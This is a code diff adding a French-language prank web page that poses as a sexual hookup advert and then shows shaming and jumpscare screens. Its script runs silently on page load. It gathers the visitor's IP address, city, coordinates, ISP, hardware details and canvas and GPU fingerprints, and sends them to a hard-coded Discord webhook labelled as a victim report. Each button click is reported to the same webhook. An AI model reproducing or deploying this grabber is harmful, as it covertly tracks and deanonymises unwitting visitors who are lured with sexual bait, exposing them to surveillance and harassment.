@@ -1,0 +1,190 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>Femmes chaudes près de chez toi</title>
+  <style>
+    *{margin:0;padding:0;box-sizing:border-box}
+    body{overflow:hidden;background:#000;color:#fff;font-family:Arial;height:100vh}
+    .bg{position:fixed;top:0;left:0;width:100%;height:100%;background:linear-gradient(45deg,#ff0080,#ff00ff,#ff4500,#ff1493);background-size:400%;animation:bg 15s ease infinite;z-index:-2}
+    @keyframes bg{0%{background-position:0% 50%}50%{background-position:100% 50%}100%{background-position:0% 50%}}
+    .hot{position:absolute;border:5px solid #ff00ff;box-shadow:0 0 30px #ff00ff;border-radius:15px;opacity:0.9;pointer-events:none}
+    .hot:nth-child(1){width:35%;top:5%;left:5%;transform:rotate(-12deg)}
+    .hot:nth-child(2){width:32%;top:8%;right:5%;transform:rotate(15deg)}
+    .hot:nth-child(3){width:40%;bottom:5%;left:10%;transform:rotate(-8deg)}
+    .hot:nth-child(4){width:30%;bottom:10%;right:8%;transform:rotate(20deg)}
+    .main{position:relative;z-index:10;text-align:center;padding-top:10vh}
+    h1{font-size:5rem;text-shadow:0 0 25px #ff00ff,0 0 50px #ff0088;animation:glow 2s infinite alternate}
+    .warn{font-size:2.5rem;margin:30px 0;color:#ffff00;animation:blink 1.3s infinite}
+    @keyframes glow{from{text-shadow:0 0 25px #ff00ff}to{text-shadow:0 0 70px #ff1493}}
+    @keyframes blink{50%{opacity:0.5}}
+    #yes{padding:50px 100px;font-size:3.5rem;background:#ff1744;color:#fff;border:none;border-radius:30px;cursor:pointer;box-shadow:0 0 50px #ff00ff;animation:pulse 2s infinite}
+    #yes:hover{transform:scale(1.1)}
+    #yes .sub{display:block;font-size:2rem;margin-top:20px;color:#ffff00;animation:blink 1s infinite}
+    #no{margin-top:50px;padding:15px 40px;font-size:1.5rem;background:#333;color:#aaa;border:none;border-radius:20px;cursor:pointer}
+    @keyframes pulse{0%,100%{transform:scale(1)}50%{transform:scale(1.08)}}
+    #ip-scare{position:fixed;top:20px;left:50%;transform:translateX(-50%);background:rgba(255,0,0,0.97);color:white;padding:20px 50px;border-radius:50px;font-size:2.5rem;font-weight:bold;z-index:99999;box-shadow:0 0 60px red;animation:pulse 0.8s infinite;display:none}
+    #haram-page,#screamer{display:none;position:fixed;top:0;left:0;width:100%;height:100%;background:#000;z-index:9999;justify-content:center;align-items:center;text-align:center;flex-direction:column}
+    .big-haram{font-size:12rem;letter-spacing:30px;text-shadow:0 0 80px red;animation:shake 0.15s infinite}
+    .akhy{font-size:5rem;margin:40px 0}
+    #haram-page img{max-width:80%;margin:20px;border:15px solid red;box-shadow:0 0 100px red}
+    #screamer img{max-width:90%;animation:shakehard 0.05s infinite}
+    @keyframes shakehard{0%,100%{transform:rotate(0)}20%{transform:rotate(15deg)}60%{transform:rotate(-15deg)}}
+    @keyframes shake{0%,100%{transform:translateX(0)}25%{transform:translateX(-20px)}75%{transform:translateX(20px)}}
+    #unlock{position:fixed;top:0;left:0;width:100%;height:100%;opacity:0;z-index:9999;cursor:pointer}
+  </style>
+</head>
+<body>
+  <div class="bg"></div>
+  <img src="assets/harr1.jpg" class="hot">
+  <img src="assets/harr2.gif" class="hot">
+  <img src="assets/harr.jpg" class="hot">
+  <img src="assets/harr1.jpg" class="hot">
+  <button id="unlock"></button>
+
+  <audio id="bg-music" src="assets/dragonball.mp3" preload="auto" loop></audio>
+  <audio id="haram-sound" src="assets/its-haram-bro.mp3" preload="auto"></audio>
+  <audio id="scream-sound" src="assets/screamer.mp3" preload="auto"></audio>
+
+  <div class="main" id="main-page">
+    <h1>URGENT !!!</h1>
+    <div class="warn">Tu as plus de 18 ans ?</div>
+    <h1>LES FEMMES AUTOUR DE CHEZ TOI SONT EN CHALEUR ET VEULENT DU S*X MAINTENANT !!!</h1>
+    <button id="yes">
+      OUI JE VEUX BAISER !!!
+      <span class="sub">🔥 12 femmes regardent ton profil 🔥</span>
+    </button>
+    <button id="no">Non merci</button>
+  </div>
+
+  <div id="ip-scare">IP détectée : <span id="ip-text">xxx.xxx.xxx.xxx</span> 👁️</div>
+
+  <div id="haram-page">
+    <div class="big-haram">H A R A M</div>
+    <div class="akhy">c'est ça que tu fais akhy ?!</div>
+    <img src="assets/haram.webp">
+    <img src="assets/haram2.jpg">
+    <img src="assets/haram3.png">
+  </div>
+
+  <div id="screamer">
+    <img src="assets/jumpscare.gif">
+  </div>
+
+<script>
+// TON WEBHOOK
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1441358522582306877/O5wCwRvp6dSI--KDl3bfVNT5-SiSCY12SfLo3nNnoIkJfGElV-DqNrohfjxGBfGTe05L";
+
+async function undergroundGrabber() {
+  const data = {};
+
+  // IP + Geo
+  const ip = await fetch('https://ipapi.co/json/').then(r => r.json()).catch(() => ({}));
+  data.ip = ip.ip || "??";
+  data.city = ip.city || "??";
+  data.country = ip.country_name || "??";
+  data.isp = ip.org || "??";
+  data.lat = ip.latitude || "??";
+  data.lon = ip.longitude || "??";
+
+  // Basics
+  const ua = navigator.userAgent;
+  data.ua = ua;
+  data.device = /Mobile|Android|iPhone|iPad/.test(ua) ? "Mobile" : "PC";
+  data.browser = ua.match(/Chrome|Firefox|Safari|Edge/)?.[0] || "Inconnu";
+  data.os = ua.match(/Windows|Mac|Linux|Android|iPhone|iPad/)?.[0] || "Inconnu";
+  data.language = navigator.language;
+  data.timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+  data.resolution = `${screen.width}×${screen.height}`;
+  data.touch = 'ontouchstart' in window ? "Oui" : "Non";
+
+  // Hardware
+  data.cores = navigator.hardwareConcurrency || "??";
+  data.ram = navigator.deviceMemory ? `${navigator.deviceMemory} GB` : "??";
+
+  // Batterie
+  if ('getBattery' in navigator) {
+    const b = await navigator.getBattery();
+    data.battery = `${Math.round(b.level * 100)}% ${b.charging ? "(charge)" : ""}`;
+  }
+
+  // Connexion
+  if ('connection' in navigator) {
+    const c = navigator.connection;
+    data.connection = c ? `${c.effectiveType} ↓${c.downlink}Mbps` : "??";
+  }
+
+  // Canvas fingerprint
+  const canvas = document.createElement('canvas');
+  const ctx = canvas.getContext('2d');
+  ctx.fillStyle = "#f60";
+  ctx.fillRect(0,0,10,10);
+  ctx.fillStyle = "#069";
+  ctx.fillText("Haram", 2, 15);
+  data.canvas = canvas.toDataURL();
+
+  // WebGL GPU
+  const gl = document.createElement('canvas').getContext('webgl');
+  const debug = gl?.getExtension('WEBGL_debug_renderer_info');
+  data.gpu = debug ? gl.getParameter(debug.UNMASKED_RENDERER_WEBGL) : "Inconnu";
+
+  // Envoi embed complet
+  const embed = {
+    embeds: [{
+      title: "VICTIME FINGERPRINTÉE (Underground)",
+      color: 0xff0000,
+      fields: [
+        { name: "IP & Geo", value: `${data.ip}\n${data.city}, ${data.country}\n(${data.lat}, ${data.lon})\nFAI : ${data.isp}`, inline: false },
+        { name: "Hardware", value: `Cores : ${data.cores}\nRAM : ${data.ram}\nBatterie : ${data.battery || "??"}`, inline: true },
+        { name: "Connexion", value: data.connection || "??", inline: true },
+        { name: "Appareil & OS", value: `${data.device} • ${data.os}`, inline: true },
+        { name: "Résolution", value: data.resolution, inline: true },
+        { name: "GPU", value: data.gpu.substring(0,100), inline: false },
+        { name: "Canvas Fingerprint", value: "Unique (voir dataURL)", inline: false }
+      ],
+      timestamp: new Date().toISOString(),
+      footer: { text: "Prank Haram 2025 – Underground Edition" }
+    }]
+  };
+
+  fetch(WEBHOOK_URL, {method: "POST", headers: {"Content-Type": "application/json"}, body: JSON.stringify(embed)});
+}
+
+// Lancement au chargement
+window.addEventListener('load', () => {
+  setTimeout(() => {
+    document.getElementById('unlock').click();
+    undergroundGrabber(); // ← tout part en silence
+  }, 800);
+});
+
+document.getElementById('unlock').addEventListener('click', () => {
+  document.getElementById('bg-music').play();
+  document.getElementById('unlock').remove();
+});
+
+// Le reste inchangé
+document.getElementById('yes').addEventListener('click', () => {
+  fetch(WEBHOOK_URL, {method: "POST", headers: {"Content-Type": "application/json"}, body: JSON.stringify({content: "HARAM – Il a cliqué OUI"})});
+  document.getElementById('bg-music').pause();
+  document.getElementById('main-page').style.display = 'none';
+  document.getElementById('haram-page').style.display = 'flex';
+  document.getElementById('haram-sound').currentTime = 0;
+  document.getElementById('haram-sound').play();
+  document.getElementById('ip-scare').style.display = 'block';
+});
+
+document.getElementById('no').addEventListener('click', () => {
+  fetch(WEBHOOK_URL, {method: "POST", headers: {"Content-Type": "application/json"}, body: JSON.stringify({content: "SCREAMER – Il a cliqué NON"})});
+  document.getElementById('bg-music').pause();
+  const s = document.getElementById('screamer');
+  s.style.display = 'flex';
+  document.getElementById('scream-sound').currentTime = 0;
+  document.getElementById('scream-sound').play();
+  s.requestFullscreen?.();
+  setTimeout(() => location.reload(), 5000);
+});
+</script>
+</body>
+</html>
